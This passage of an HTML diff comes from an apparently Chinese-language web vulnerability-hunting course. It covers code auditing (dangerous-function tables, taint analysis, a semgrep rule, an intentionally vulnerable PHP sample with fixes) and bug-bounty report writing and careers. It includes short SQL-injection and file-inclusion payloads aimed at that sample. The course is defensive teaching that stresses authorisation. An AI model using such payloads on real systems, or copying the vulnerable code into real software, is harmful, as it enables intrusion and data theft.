+<div class="tbl"><table><thead><tr><th>类别</th><th>函数</th></tr></thead><tbody><tr><td>命令执行</td><td><code>system</code> <code>exec</code> <code>shell_exec</code> <code>passthru</code> <code>popen</code> 反引号</td></tr><tr><td>代码执行</td><td><code>eval</code> <code>assert</code> <code>preg_replace /e</code>(旧) <code>create_function</code>(旧)</td></tr><tr><td>文件操作</td><td><code>include</code> <code>require</code> <code>file_get_contents</code> <code>file_put_contents</code></td></tr><tr><td>反序列化</td><td><code>unserialize</code> phar 流</td></tr><tr><td>SQL</td><td><code>mysqli_query</code> / <code>PDO::query</code> 拼接(无预编译)</td></tr><tr><td>XXE</td><td><code>simplexml_load_string</code> DOMDocument</td></tr></tbody></table></div>
+<h4>Java</h4>
+<div class="tbl"><table><thead><tr><th>类别</th><th>位置</th></tr></thead><tbody><tr><td>命令执行</td><td><code>Runtime.exec</code> <code>ProcessBuilder</code></td></tr><tr><td>反序列化</td><td><code>ObjectInputStream.readObject</code>、fastjson/jackson <code>parseObject</code>(开 autotype)</td></tr><tr><td>SQL</td><td>MyBatis <code>${}</code>(区别 <code>#{}</code> 预编译)</td></tr><tr><td>表达式</td><td>SpEL、OGNL、EL 注入</td></tr><tr><td>JNDI</td><td><code>InitialContext.lookup(可控)</code></td></tr><tr><td>SSRF</td><td><code>URL.openStream</code> <code>HttpClient</code> 可控 URL</td></tr><tr><td>路径遍历</td><td><code>new File(可控)</code>、<code>Files.*</code></td></tr></tbody></table></div>
+<h4>Python</h4>
+<div class="tbl"><table><thead><tr><th>类别</th><th>位置</th></tr></thead><tbody><tr><td>命令执行</td><td><code>os.system</code> <code>os.popen</code> <code>subprocess</code>(shell=True)</td></tr><tr><td>代码执行</td><td><code>eval</code> <code>exec</code> <code>pickle.loads</code></td></tr><tr><td>SQL</td><td>游标 SQL 字符串拼接(区别参数化 <code>execute(sql, params)</code>)</td></tr><tr><td>SSTI</td><td><code>render_template_string(拼接)</code> <code>Template(拼接)</code></td></tr><tr><td>反序列化</td><td><code>yaml.load</code>(无 Loader 参数)</td></tr></tbody></table></div>
+<hr>
+<h3>四、污点分析思维(人肉版)</h3>
+<p>对每个 sink 回答三问:</p>
+<pre><code class="lang-txt">1. 这个参数从哪来?(source:请求/数据库/文件)
+2. 中途被处理过吗?(转义/过滤/编码 —— 处理是否可绕过)
+3. 到达 sink 时还残留可控内容吗?</code></pre>
+<p>示例(PHP):</p>
+<pre><code class="lang-php">$id = $_GET['id'];
+$id = str_replace("'", '', $id);           // 只防了单引号
+$sql = "SELECT * FROM u WHERE id = " . $id; // 数字型无引号 → 单引号过滤毫无意义
+mysqli_query($conn, $sql);</code></pre>
+<p>→ 结论:数字型注入,过滤无效。<strong>审计的价值就在这类"防御错位"。</strong></p>
+<hr>
+<h3>五、工具辅助</h3>
+<h4>semgrep(规则化静态扫描,免费)</h4>
+<pre><code class="lang-bash">semgrep --config=p/php --config=p/secrets ./project</code></pre>
+<p>自定义规则示例(找拼接 SQL):</p>
+<pre><code class="lang-yaml">rules:
+  - id: php-sqli-concat
+    patterns:
+      - pattern: mysqli_query($C, $SQL . $_GET[$P])
+    message: Possible SQL injection via GET parameter
+    severity: ERROR
+    languages: [php]</code></pre>
+<h4>其他</h4>
+<div class="tbl"><table><thead><tr><th>工具</th><th>定位</th></tr></thead><tbody><tr><td>SonarQube</td><td>代码质量+安全,社区版够用</td></tr><tr><td>Fortify / Checkmarx</td><td>商业重炮,企业常见(看报告的能力很重要)</td></tr><tr><td>IDE 全局搜索</td><td><strong>最朴素也最常用</strong>:Ctrl+Shift+F 搜危险函数</td></tr><tr><td>CodeQL</td><td>GitHub 出品,数据流分析,进阶必学</td></tr></tbody></table></div>
+<blockquote>工具报出来的是"可疑点",<strong>确认靠人</strong>。误报率高的工具同样有价值:帮你快速圈定阅读范围。</blockquote>
+<hr>
+<h3>六、框架专项风险点</h3>
+<div class="tbl"><table><thead><tr><th>框架</th><th>高频风险</th></tr></thead><tbody><tr><td>ThinkPHP</td><td>路由解析历史 RCE(如 5.x 经典洞)、where 数组注入</td></tr><tr><td>Laravel</td><td>反序列化/phar(结合文件操作点)、.env 泄露、debug 模式</td></tr><tr><td>Spring</td><td>actuator 暴露、SpEL 注入、mybatis ${}、Shiro/旧依赖</td></tr><tr><td>Flask</td><td>debug 模式 PIN、SSTI、secret_key 泄漏 → session 伪造</td></tr><tr><td>Django</td><td>debug 泄漏、模板自动转义被 <code>mark_safe</code> 打破</td></tr></tbody></table></div>
+<hr>
+<h3>完整示例:20 行留言板代码的审计全过程</h3>
+<p>下面是一段典型自研代码。先自己审 5 分钟(拿张纸写下可疑点),再看逐行分析 —— 差距就是你的提升点。</p>
+<pre><code class="lang-php">01  &lt;?php
+02  $conn = mysqli_connect('localhost', 'root', '', 'site');
+03  $id   = $_GET['id'];
+04  $id   = str_replace("'", '', $id);          // 过滤单引号,防注入
+05  $lang = $_GET['lang'];
+06  $sql  = "SELECT * FROM news WHERE id = " . $id;
+07  $res  = mysqli_query($conn, $sql);
+08  $row  = mysqli_fetch_assoc($res);
+09  echo "&lt;h1&gt;" . $row['title'] . "&lt;/h1&gt;";
+10  include('tpl/' . $lang . '.php');
+11  if (isset($_GET['debug'])) { var_dump($row); }</code></pre>
+<h4>逐个 sink 的三问分析</h4>
+<ol><li><strong>第 6 行:SQL 注入(数字型)</strong><br>source:第 3 行 GET 参数。中途处理:第 4 行只删<strong>单引号</strong>。但第 6 行的注入点在数字上下文(<code>id = </code> 后面没有引号包裹)→ 根本不需要单引号就能注入,<strong>过滤完全无效</strong>。利用:<code>?id=1 union select user(),2,3-- -</code>。这是"防御错位"的经典:防御做在了错误的位置,等于没防。</li><li><strong>第 9 行:存储型 XSS(二次污染)</strong><br>输出的 <code>$row['title']</code> 来自数据库。如果新闻发布后台入库时没转义,这里就是存储型 XSS 的触发点。教训:审计要沿数据流找<strong>入库点</strong>,不能只看当前文件 —— 库里的数据也是不可信输入。</li><li><strong>第 10 行:任意文件包含(LFI)</strong><br>前缀 <code>tpl/</code> 和后缀 <code>.php</code> 固定,但中间的 <code>$lang</code> 完全可控 → <code>?lang=../uploads/shell</code> 目录穿越出上传目录,配合第 06 课的图片马 getshell。PHP &lt; 5.3.4 还可用 <code>%00</code> 截断。</li><li><strong>第 11 行:debug 后门</strong><br>带 <code>?debug</code> 就 dump 变量内容 → 信息泄露(低危),但泄露的结构信息可以辅助其他漏洞的利用。</li></ol>
+<h4>修复要点(一处一行)</h4>
+<ul><li>第 6 行:改预编译;<strong>同时删掉第 4 行的无效过滤</strong> —— 让防御待在正确的位置</li><li>第 9 行:<code>htmlspecialchars($row['title'], ENT_QUOTES)</code></li><li>第 10 行:白名单映射 <code>$map = ['home'=&gt;'tpl/home.php']; include($map[$lang] ?? 'tpl/home.php');</code></li><li>第 11 行:删除,或用环境变量开关限制在开发环境</li></ul>
+<p>把这 4 个结论和第 12 课开头的"三问法"对照一遍:每个洞都是 source → 无效过滤/无过滤 → sink。方法不变,换任何代码都适用。</p>
+<hr>
+<h3>七、实战审计流程(小型开源项目)</h3>
+<pre><code class="lang-txt">1. 选项目:几百到几千星的 PHP/Python 小项目(博客、CMS、留言板)
+2. 部署跑起来(Docker 优先)
+3. 5 分钟摸清框架和路由
+4. 全局搜危险函数 → 记录所有 sink 位置
+5. 逐个回溯参数可达性 → 标记可疑点
+6. 黑盒验证可疑点 → 确认漏洞
+7. 输出审计报告(漏洞清单+代码位置+PoC+修复建议)
+8. 按项目披露政策 responsibly 提交(很多开源项目欢迎安全报告)</code></pre>
+<hr>
+<h3>动手实验</h3>
+<ol><li>审计一个 PHP 小型 CMS(自己 GitHub 搜 "php blog cms",或用学校/公司内部旧项目 —— 需授权),目标:找到 ≥2 个漏洞(至少 1 个 SQLi 或 1 个任意文件操作)。</li><li>用 semgrep 扫同一个项目,对比工具结果与你人工审计的差异,写 200 字评价。</li><li>给第 1 题找到的漏洞各写一段修复 diff(如何改代码)。</li><li>阅读 MyBatis 文档中 <code>#{}</code> 与 <code>${}</code> 的区别,在代码里找出 3 处 <code>${}</code> 并判断是否可达。</li><li>通读 DVWA 全部源的"impossible"等级实现,总结它做对了什么。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能默写审计五步路径</span></li><li class="chk"><input type="checkbox"><span>能背出三门语言各 5 个危险函数</span></li><li class="chk"><input type="checkbox"><span>能对一个 sink 完成三问式污点回溯</span></li><li class="chk"><input type="checkbox"><span>写出过一个 semgrep 自定义规则并跑通</span></li><li class="chk"><input type="checkbox"><span>完成一次真实开源项目审计并产出报告</span></li></ul>
+</section>
+<section class="lesson" id="lesson-13">
+<h3>学习目标</h3>
+<ul><li>写出"厂商一眼接受、无需追问"的漏洞报告</li><li>建立可持续的知识管理体系</li><li>明确职业路径与面试准备</li></ul>
+<hr>
+<h3>一、漏洞报告(价值变现的最后一公里)</h3>
+<p><strong>同一个漏洞,报告差 → 被低估/被拒;报告好 → 高定级高奖励。</strong></p>
+<h4>1.1 报告模板(直接套用)</h4>
+<pre><code class="lang-markdown">## 标题
+[漏洞类型] [资产/功能] 存在 XX 越权,可查看任意用户订单
+
+## 漏洞等级(自评)
+高危(CVSS 8.1 / 参考厂商标准)
+
+## 目标
+https://example.com/api/order/{id}(scope 内,见规则页)
+
+## 漏洞类型
+CWE-639 水平越权(不安全的直接对象引用)
+
+## 发现过程
+1. 走查订单列表功能,发现 /api/order/{id} 返回完整订单详情
+2. 订单号为顺序自增,怀疑未校验属主
+
+## 复现步骤
+1. 账号 A(uid=10001)登录,获取测试 Cookie:
+   Cookie: session=xxxx
+2. 请求自己订单:GET /api/order/20001 → 200,返回 A 的订单
+3. 修改为相邻 ID:GET /api/order/20002 → 200,返回他人订单数据
+   (响应体含收货人姓名、手机号、地址 —— 见截图,已脱敏)
+
+## 影响分析
+可遍历全部订单 → 泄漏全量用户 PII(姓名/手机/地址),影响用户隐私
+与合规(个保法)
+
+## 修复建议
+1. 服务端校验资源属主:WHERE order_id=? AND uid=当前会话uid
+2. 订单号改用不可枚举标识(UUID);接口增加限流
+
+## 证据
+- 请求/响应原文(见附件,关键 ID 已脱敏)
+- 对比截图 ×2
+
+(全程未修改任何数据、未导出任何用户信息)</code></pre>
+<h4>1.2 好报告 vs 差报告</h4>
+<div class="tbl"><table><thead><tr><th>差</th><th>好</th></tr></thead><tbody><tr><td>"有个 XSS,你们看看"</td><td>类型+位置+触发条件+影响+修复,五要素齐全</td></tr><tr><td>贴一段 payload 完事</td><td>完整 HTTP 请求/响应原文,任何人可照做复现</td></tr><tr><td>"可以 Getshell 拿服务器"</td><td>只说做过的、验证过的影响;不过度宣称</td></tr><tr><td>60 张无标注截图</td><td>3 张关键截图,红框标注重点</td></tr></tbody></table></div>
+<h4>1.3 证据规范</h4>
+<ul><li><strong>脱敏</strong>:手机号/身份证打码,证明存在即可。</li><li><strong>最小化</strong>:不导出数据库,不放真实用户数据全文。</li><li><strong>可复现</strong>:步骤编号,环境写清(浏览器/账号状态)。</li><li>自评等级用 CVSS 辅助:NVD 官网计算器;但不与厂商争等级,先沟通。</li></ul>
+<hr>
+<h3>二、知识管理体系</h3>
+<h4>2.1 笔记结构建议(Obsidian)</h4>
+<pre><code class="lang-txt">vault/
+├── 漏洞档案/        # 每个研究过的漏洞/CVE 一篇(模板:原理/条件/利用/修复)
+├── payload库/       # 按漏洞类型归档,带"验证过/未验证"标记
+├── 目标笔记/        # 每个赏金目标的 scope、资产、已测、思路
+├── writeup/         # CTF 与靶场复盘
+└── 每周复盘/        # 本周产出、卡点、下周计划</code></pre>
+<h4>2.2 信息源(精选,防信息过载)</h4>
+<div class="tbl"><table><thead><tr><th>类型</th><th>推荐</th></tr></thead><tbody><tr><td>技术社区</td><td>先知社区、FreeBuf、安全客、PortSwigger Blog、Google Project Zero Blog</td></tr><tr><td>漏洞情报</td><td>NVD、GitHub Advisory、HackerOne Hacktivity</td></tr><tr><td>工具动态</td><td>nuclei-templates 仓库、各工具 GitHub Release</td></tr><tr><td>会议资料</td><td>DEF CON / BlackHat 资料、KCon、XCon(资料公开后精读)</td></tr><tr><td>关注原则</td><td><strong>深挖 2~3 个高质量源 &gt; 收藏 50 个公众号</strong></td></tr></tbody></table></div>
+<hr>
+<h3>三、职业发展路径</h3>
+<h4>3.1 岗位地图</h4>
+<div class="tbl"><table><thead><tr><th>岗位</th><th>日常</th><th>与本课程关系</th></tr></thead><tbody><tr><td>渗透测试工程师(乙方)</td><td>按授权对客户系统测试、出报告</td><td>本课程即核心技能</td></tr><tr><td>安全工程师(甲方)</td><td>SRC 运营、SDL、代码审计、应急</td><td>12 课重点</td></tr><tr><td>红队/攻防专家</td><td>实战攻防演习、APT 研究</td><td>本课程+内网+免杀(进阶)</td></tr><tr><td>安全研究员</td><td>挖 0day、写 exploit、发议题</td><td>深挖某一领域(二进制/云/移动)</td></tr><tr><td>赏金猎人</td><td>自由职业,按洞收费</td><td>11 课玩法</td></tr></tbody></table></div>
+<h4>3.2 面试高频考点串讲(本课程全覆盖)</h4>
+<pre><code class="lang-txt">- SQL 注入原理与防御、盲注怎么写(03)
+- XSS 三类与 CSP 绕过思路(04)
+- CSRF 与 SSRF 的区别(04/05)
+- 文件上传 getshell 的完整思路(06)
+- 反序列化原理 + 一个你复现过的 CVE(07)
+- IDOR 测试方法论(08)
+- Burp 用法、Intruder 模式(09)
+- 一段代码审计题(现场找洞)(12)
+- 讲一个你挖过的洞全过程(13 的报告功底)</code></pre>
+<h4>3.3 证书参考(可选)</h4>
+<ul><li>CISP-PTE(国内渗透)、OSCP(国际实操型,认可度高)、CompTIA Security+(入门)。</li><li>证书是敲门砖,<strong>实战履历(SRC 排名、CTF 成绩、审计报告)比证书更硬</strong>。</li></ul>
+<hr>
+<h3>四、课程毕业标准(自检)</h3>
+<p>全部满足即完成本课程:</p>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能独立完成"资产梳理 → 功能走查 → 测试 → 复现 → 报告"全流程</span></li><li class="chk"><input type="checkbox"><span>提交过 ≥1 个有效漏洞(SRC/EDUSRC/CNVD/开源项目任一渠道)</span></li><li class="chk"><input type="checkbox"><span>有 ≥1 篇公开 writeup 或技术笔记</span></li><li class="chk"><input type="checkbox"><span>能现场审计一段陌生代码并说出可疑点</span></li><li class="chk"><input type="checkbox"><span>形成了自己的测试 checklist 与笔记库</span></li></ul>
+<h3>五、下一步(毕业之后)</h3>
+<ol><li><strong>纵向加深</strong>:选一个方向 —— 内网渗透(AD 环境)、云安全(容器/公有云)、移动安全(Android/iOS)、二进制(Pwn)、AI 安全(Prompt 注入/模型安全)。</li><li><strong>横向拓宽</strong>:把 Web 方法论迁移到小程序、APP、IoT 控制台的 API 测试。</li><li><strong>持续输出</strong>:写博客/在社区发文章,输出是最好的履历。</li><li><strong>保持敬畏</strong>:技术越强,边界越重要。授权、最小影响、负责任披露 —— 职业生涯长于任何一个洞。</li></ol>
+<hr>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能按模板独立写出一份完整漏洞报告</span></li><li class="chk"><input type="checkbox"><span>报告证据做到"脱敏+最小化+可复现"</span></li><li class="chk"><input type="checkbox"><span>笔记库四大分区已建立并有内容</span></li><li class="chk"><input type="checkbox"><span>能说出自己的下一步方向及对应资源</span></li></ul>
+</section>
+    </div>
+    <div id="pager">
+      <button id="prevBtn" class="btn">← 上一课</button>
+      <button id="nextBtn" class="btn">下一课 →</button>
+    </div>
+  </main>
+</div>
+
+<script>
+var LESSONS = [{"id": "readme", "title": "课程总览", "group": "开始", "num": "★"}, {"id": "00", "title": "准备篇:法律与环境", "group": "基础篇", "num": "00"}, {"id": "01", "title": "Web 安全基础", "group": "基础篇", "num": "01"}, {"id": "02", "title": "信息收集", "group": "基础篇", "num": "02"}, {"id": "03", "title": "SQL 注入", "group": "漏洞篇", "num": "03"}, {"id": "04", "title": "XSS 与客户端漏洞", "group": "漏洞篇", "num": "04"}, {"id": "05", "title": "SSRF 与 XXE", "group": "漏洞篇", "num": "05"}, {"id": "06", "title": "上传、包含与命令注入", "group": "漏洞篇", "num": "06"}, {"id": "07", "title": "反序列化与 SSTI", "group": "漏洞篇", "num": "07"}, {"id": "08", "title": "逻辑漏洞与越权", "group": "漏洞篇", "num": "08"}, {"id": "09", "title": "工具链", "group": "实战篇", "num": "09"}, {"id": "ai", "title": "AI 辅助漏洞挖掘", "group": "实战篇", "num": "AI"}, {"id": "10", "title": "靶场与 CTF 实战", "group": "实战篇", "num": "10"}, {"id": "11", "title": "SRC 与漏洞赏金", "group": "实战篇", "num": "11"}, {"id": "12", "title": "代码审计入门", "group": "实战篇", "num": "12"}, {"id": "13", "title": "报告写作与成长", "group": "实战篇", "num": "13"}];
+(function(){
+  'use strict';
+  var $ = function(s){ return document.querySelector(s); };
+  var links = Array.prototype.slice.call(document.querySelectorAll('#menu a'));
+  var sections = Array.prototype.slice.call(document.querySelectorAll('#content > section'));
+  var byId = {}; LESSONS.forEach(function(x){ byId[x.id] = x; });
+  var curId = null;
+
+  var store = {
+    get:function(k){ try{return localStorage.getItem(k);}catch(e){return null;} },
+    set:function(k,v){ try{localStorage.setItem(k,v);}catch(e){} }
+  };
+
+  /* ---------- 简易语法高亮 ---------- */
+  var KW = {
+    bash:'if then else fi for while do done case esac echo cd git docker compose run python python3 pip sudo apt apt-get curl wget grep ls cat chmod cp mv rm mkdir touch tar ssh find sed export source sqlmap nmap ffuf dirsearch httpx subfinder amass nuclei semgrep arjun whois base64 xxd nc'.split(/\s+/),
+    sql:'select from where union order by and or insert into update delete drop tables table databases database columns schema limit sleep if concat substr ascii length extractvalue updatexml outfile information_schema version user not null case when else end count distinct mid floor rand'.split(/\s+/),
+    php:'function return if else elseif foreach for while echo include require new class public private protected static unserialize serialize system exec eval unset print phpinfo prepare execute'.split(/\s+/),
+    python:'import from def return if elif else for while in not and or class with as try except finally print lambda global raise yield pass break continue pickle loads dumps'.split(/\s+/),
+    js:'function return if else for while new document window fetch alert const let var async await true false null this'.split(/\s+/),
+    java:'public private protected class new import return void static final throws try catch extends implements Object String Runtime ProcessBuilder PreparedStatement int boolean'.split(/\s+/),
+    http:'GET POST PUT DELETE OPTIONS HEAD HTTP/1.1 HTTP/1.0 HTTP/2 Content-Type Cookie Set-Cookie Host User-Agent Content-Length Location Referer Origin Authorization X-Forwarded-For X-Frame-Options Content-Security-Policy Access-Control-Allow-Origin Access-Control-Allow-Credentials Accept Connection Cache-Control'.split(/\s+/),
+    yaml:[]
+  };
+  function escRe(s){ return s.replace(/[.*+?^${}()|[\]\\]/g,'\\$&'); }
+  function highlight(){
+    var comments = {
+      sql:'--(?=\\s|$)[^\\n]*',
+      bash:'#[^\\n]*', yaml:'#[^\\n]*', python:'#[^\\n]*',
+      php:'//[^\\n]*', js:'//[^\\n]*', java:'//[^\\n]*'
+    };
+    document.querySelectorAll('pre code').forEach(function(el){
+      var m = (el.className||'').match(/lang-([\w-]+)/);
+      var lang = m ? m[1] : '';
+      var parts = [];
+      if(comments[lang]) parts.push(comments[lang]);
+      parts.push('"(?:[^"\\\\\\n]|\\\\.)*"', "'(?:[^'\\\\\\n]|\\\\.)*'");
+      var kws = KW[lang] || [];
+      if(kws.length) parts.push('\\b(?:'+kws.map(escRe).join('|')+')\\b');
+      if(lang==='php') parts.push('\\$[A-Za-z_][\\w]*');
+      parts.push('\\b\\d+(?:\\.\\d+)?\\b');
+      var re = new RegExp('('+parts.join('|')+')','gi');
+      el.innerHTML = el.innerHTML.replace(re, function(tok){
+        var cls = 'tok-kw';
+        if(/^["']/.test(tok)) cls = 'tok-str';
+        else if(/^#/.test(tok) || /^\/\//.test(tok) || /^--/.test(tok)) cls = 'tok-cm';
+        else if(/^\$/.test(tok)) cls = 'tok-var';
+        else if(/^\d/.test(tok)) cls = 'tok-num';
+        return '<span class="'+cls+'">'+tok+'</span>';
+      });
+    });
+  }
+
+  /* ---------- 进度 ---------- */
+  var done = new Set();
+  try{ JSON.parse(store.get('vhc_done_v1')||'[]').forEach(function(x){done.add(x);}); }catch(e){}
+  function refreshDone(){
+    links.forEach(function(a){ a.classList.toggle('done', done.has(a.dataset.id)); });
+    $('#progressText').textContent = '已完成 ' + done.size + ' / ' + LESSONS.length + ' 课';
+    $('#progressBar').style.width = Math.round(done.size/LESSONS.length*100) + '%';
+    if(curId) updateDoneBtn();
+  }
+  function updateDoneBtn(){
+    var b = $('#doneBtn');
+    if(done.has(curId)){ b.textContent='✓ 已完成'; b.classList.add('done'); }
+    else{ b.textContent='标记完成'; b.classList.remove('done'); }
+  }
+  $('#doneBtn').addEventListener('click', function(){
+    if(done.has(curId)) done.delete(curId); else done.add(curId);
+    store.set('vhc_done_v1', JSON.stringify(Array.from(done)));
+    refreshDone();
+  });
+
+  /* ---------- 路由切换 ---------- */
+  function show(id){
+    if(!byId[id]) id = LESSONS[0].id;
+    curId = id;
+    sections.forEach(function(s){ s.classList.toggle('active', s.id === 'lesson-'+id); });
+    links.forEach(function(a){ a.classList.toggle('on', a.dataset.id === id); });
+    var cur = byId[id];
+    $('#crumb').innerHTML = '<small>'+cur.group+'</small>'+cur.title;
+    document.title = cur.title + ' · 漏洞挖掘学习课程';
+    var i = LESSONS.findIndex(function(x){return x.id===id;});
+    $('#prevBtn').style.visibility = i>0 ? 'visible' : 'hidden';
+    $('#nextBtn').style.visibility = i<LESSONS.length-1 ? 'visible' : 'hidden';
+    updateDoneBtn();
+    window.scrollTo(0,0);
+    if(history.replaceState) history.replaceState(null,'','#'+id);
+    document.body.classList.remove('nav-open');
+  }
+  function route(){ show((location.hash||'#'+LESSONS[0].id).slice(1)); }
+  window.addEventListener('hashchange', route);
+  $('#prevBtn').addEventListener('click', function(){
+    var i = LESSONS.findIndex(function(x){return x.id===curId;});
+    if(i>0) location.hash = LESSONS[i-1].id;
+  });
+  $('#nextBtn').addEventListener('click', function(){
+    var i = LESSONS.findIndex(function(x){return x.id===curId;});
+    if(i<LESSONS.length-1) location.hash = LESSONS[i+1].id;
+  });
+  document.addEventListener('keydown', function(e){
+    if(/INPUT|TEXTAREA|SELECT/.test(e.target.tagName)) return;
+    var i = LESSONS.findIndex(function(x){return x.id===curId;});
+    if(e.key==='ArrowLeft' && i>0) location.hash = LESSONS[i-1].id;
+    if(e.key==='ArrowRight' && i<LESSONS.length-1) location.hash = LESSONS[i+1].id;
+  });
+
+  /* ---------- 移动端侧栏 ---------- */
+  $('#menuToggle').addEventListener('click', function(){ document.body.classList.toggle('nav-open'); });
+  $('#scrim').addEventListener('click', function(){ document.body.classList.remove('nav-open'); });
+
+  /* ---------- 菜单搜索 ---------- */
+  $('#menuSearch').addEventListener('input', function(e){
+    var q = e.target.value.trim().toLowerCase();
+    links.forEach(function(a){
+      a.style.display = (!q || a.textContent.toLowerCase().indexOf(q)>-1) ? '' : 'none';
+    });
+    document.querySelectorAll('#menu .group').forEach(function(g){
+      var any=false, el=g.nextElementSibling;
+      while(el && !el.classList.contains('group')){
+        if(el.tagName==='A' && el.style.display!=='none') any=true;
+        el = el.nextElementSibling;
+      }
+      g.style.display = any ? '' : 'none';
+    });
+  });
+
+  /* ---------- 打印全部 ---------- */
+  $('#printBtn').addEventListener('click', function(){ window.print(); });
+
+  /* ---------- 初始化 ---------- */
+  highlight();
+  refreshDone();
+  route();
+})();
+</script>
+</body>
+</html>
